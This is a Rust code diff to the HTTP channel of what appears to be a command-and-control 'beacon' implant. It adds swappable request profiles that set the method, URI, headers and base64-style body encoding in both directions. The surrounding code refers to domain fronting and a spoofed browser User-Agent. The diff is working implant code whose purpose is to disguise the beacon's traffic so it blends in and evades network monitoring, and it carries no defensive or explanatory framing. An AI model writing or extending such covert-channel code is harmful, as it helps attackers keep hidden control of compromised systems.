@@ -257,6 +257,10 @@ pub struct HttpChannel {
     /// results+BYE), so a cycle costs one TCP connect instead of three. The
     /// channel is dropped when the cycle ends, so no idle socket outlives it.
     stream: Option<TcpStream>,
+    /// The shape of the request: method, URI, headers and body encoding.
+    /// The stock profile is the channel this file had before profiles
+    /// existed, so a beacon built with none behaves exactly as it did.
+    profile: crate::profile_http::Profile,
 }
 
 impl HttpChannel {
@@ -281,7 +285,23 @@ impl HttpChannel {
             out: Vec::new(),
             pending: std::collections::VecDeque::new(),
             stream: None,
+            profile: crate::profile_http::Profile::default(),
         })
+    }
+
+    /// Speak this profile instead of the stock one.
+    ///
+    /// The profile is resolved by the caller (`profile_http::resolve`), so a
+    /// name that does not exist is refused at the configuration step and not
+    /// silently replaced by the default here.
+    pub fn with_profile(mut self, profile: crate::profile_http::Profile) -> Self {
+        self.profile = profile;
+        self
+    }
+
+    /// The profile this channel speaks, for the handshake metadata.
+    pub fn profile(&self) -> &crate::profile_http::Profile {
+        &self.profile
     }
 
     fn connect(&self) -> io::Result<TcpStream> {
@@ -297,16 +317,19 @@ impl HttpChannel {
         Ok(stream)
     }
 
-    fn target(&self) -> String {
-        match &self.sid {
-            Some(sid) => format!("{}/{}", self.path, sid),
-            None => self.path.clone(),
-        }
+    fn target(&self, body_len: usize) -> String {
+        // The profile decides where the session id goes; a profile that names
+        // no `{sid}` gets the stock placement, so an empty profile and no
+        // profile are the same beacon.
+        self.profile.target(self.sid.as_deref(), body_len)
     }
 
     fn post(&mut self, allow_empty: bool) -> io::Result<()> {
-        let body = std::mem::take(&mut self.out);
-        let target = self.target();
+        // The profile encodes what travels, and the *encoded* length is what
+        // Content-Length has to say: a body sent as base64 is a third longer,
+        // and a Content-Length that names the plaintext truncates it.
+        let body = self.profile.encoding.encode(&std::mem::take(&mut self.out));
+        let target = self.target(body.len());
         if self.stream.is_none() {
             self.stream = Some(self.connect()?);
         }
@@ -327,6 +350,7 @@ impl HttpChannel {
                 &self.host_header,
                 self.port,
                 &body,
+                &self.profile,
             );
             match result {
                 Ok((status, payload, reusable)) => {
@@ -349,6 +373,14 @@ impl HttpChannel {
                 format!("http status {status}"),
             ));
         }
+        // The answer comes back in the same encoding the request went out in:
+        // the profile is one shape in both directions, and a server that
+        // answers in base64 to a base64 body is not a second profile.
+        let payload = self
+            .profile
+            .encoding
+            .decode(&payload)
+            .map_err(|e| io::Error::new(io::ErrorKind::InvalidData, e))?;
         let frames = crate::wire::split_frames(&payload)?;
         if frames.is_empty() && !allow_empty {
             return Err(io::Error::new(io::ErrorKind::UnexpectedEof, "empty response body"));
@@ -497,6 +529,7 @@ fn exchange(
     host_header: &str,
     port: u16,
     body: &[u8],
+    profile: &crate::profile_http::Profile,
 ) -> io::Result<(u16, Vec<u8>, bool)> {
     // The Host header is either the configured one (domain fronting) or
     // "host:port".
@@ -505,14 +538,11 @@ fn exchange(
     } else {
         host_header.to_string()
     };
-    let header = format!(
-        "POST {} HTTP/1.1\r\nHost: {}\r\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)\r\n\
-         Content-Type: application/octet-stream\r\nContent-Length: {}\r\n\
-         Connection: keep-alive\r\n\r\n",
-        target,
-        host,
-        body.len()
-    );
+    // The request line and the headers are the profile's.  `target` arrives
+    // already resolved by `post()` (the session id and the body length are
+    // substituted there, against the *encoded* length), so the profile's head
+    // is built with no session id here: passing one would append a second.
+    let header = profile.head_for(target, &host, body.len());
     stream.write_all(header.as_bytes())?;
     stream.write_all(body)?;
     stream.flush()?;
